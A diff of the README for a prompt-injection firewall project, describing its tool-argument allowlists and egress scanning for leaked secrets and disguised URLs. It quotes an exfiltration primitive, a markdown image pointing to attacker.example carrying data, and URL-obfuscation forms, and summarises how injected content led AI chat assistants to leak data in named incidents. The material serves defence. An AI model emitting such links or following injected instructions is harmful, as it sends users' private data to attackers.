@@ -13,7 +13,7 @@
 [![Cybersecurity Projects](https://img.shields.io/badge/Cybersecurity--Projects-Project%20%2342-red?style=flat&logo=github)](https://github.com/CarterPerez-dev/Cybersecurity-Projects/tree/main/PROJECTS/beginner/prompt-injection-firewall)
 [![Python](https://img.shields.io/badge/Python-3.14-3776AB?style=flat&logo=python&logoColor=white)](https://www.python.org)
 [![Docker](https://img.shields.io/badge/Docker-2496ED?style=flat&logo=docker&logoColor=white)](https://www.docker.com)
-[![OWASP](https://img.shields.io/badge/OWASP-LLM01%3A2025-000000?style=flat)](https://genai.owasp.org)
+[![OWASP](https://img.shields.io/badge/OWASP-LLM01%3A2026-000000?style=flat)](https://genai.owasp.org)
 [![Layers](https://img.shields.io/badge/layers-4%20invariant%20%2B%201%20scored-6D4AFF?style=flat)](#the-five-layers)
 [![Detection](https://img.shields.io/badge/detection-100%25%20%2F%2012%20classes-4457E8?style=flat)](#the-numbers-and-what-they-are-worth)
 [![False positives](https://img.shields.io/badge/hard--benign%20FPR-5.0%25-orange?style=flat)](#the-numbers-and-what-they-are-worth)
@@ -99,7 +99,7 @@ Not a stub. Every capability below is exercised by 1911 tests, a benchmark over 
 - `ARGS_ALLOWLISTED` checks values, absent keys, and rejects arguments the tool never declared. A tool that asks for the guard and lists nothing, or lists values and forgets the guard, cannot be constructed
 - `Policy.forbidden_effects` can refuse a whole class of capability, so a level or a deployment can say "no `SPEND` tools at all" without touching the registry
 - Arguments validate against a pydantic schema, and a malformed argument, or a number JSON has no way to write such as `NaN`, produces a BLOCK rather than an exception in your application
-- This is the layer that stops zero-click exfiltration of the EchoLeak shape, and almost no comparable project builds it
+- This is the layer that stops an injected document from acting through a tool, and almost no comparable project builds it
 
 **Egress that looks for the shapes a secret takes, not just the secret**
 - The firewall knows each registered secret, so it encodes the secret itself, every way on the list and at every alignment, and searches the reply for those shapes. Decoding has to guess where a blob starts and whether its padding survived. This does not
@@ -108,7 +108,7 @@ Not a stub. Every capability below is exercised by 1911 tests, a benchmark over 
 - It reads the whole reply: the prose, every tool name, and every argument name and value, each on its own and then side by side, so a secret cut in two between a subject line and a body is still a leak
 - Any URL whose host is not allowlisted is a hard stop, with suffix allowlisting so `.royalmail.com` covers its subdomains and `evilroyalmail.com` does not
 - Addresses are read the way a client follows them rather than the way a person writes them: `HTTPS:`, `//host`, `https:&#47;&#47;host`, `https:\/\/host`, `host%2Eexample`, a plain number for an IP address, and `https://vantage.example'@attacker.example`, where the allowed host is only the user name. A chat client that turns bare addresses into links reads on past a closing quote or bracket, so those do not end an address when something behind them could take it elsewhere. The authority has to start with an allowed host exactly as written, so a form the scanner does not recognize is refused, not guessed at
-- Markdown images are treated as links, because `![x](https://attacker.example/?d=DATA)` is the actual exfiltration primitive in the Slack AI and Copilot Chat incidents. The client fetches it on render and the data leaves without a click
+- Markdown images are treated as links, because `![x](https://attacker.example/?d=DATA)` is the actual exfiltration primitive in the EchoLeak and Copilot Chat incidents. The client fetches it on render and the data leaves without a click
 
 **A decision algebra that fails closed**
 - `Finding.invariant` is the load-bearing field. An invariant finding forces BLOCK regardless of policy thresholds; a scored finding is compared against them. The two are never mixed
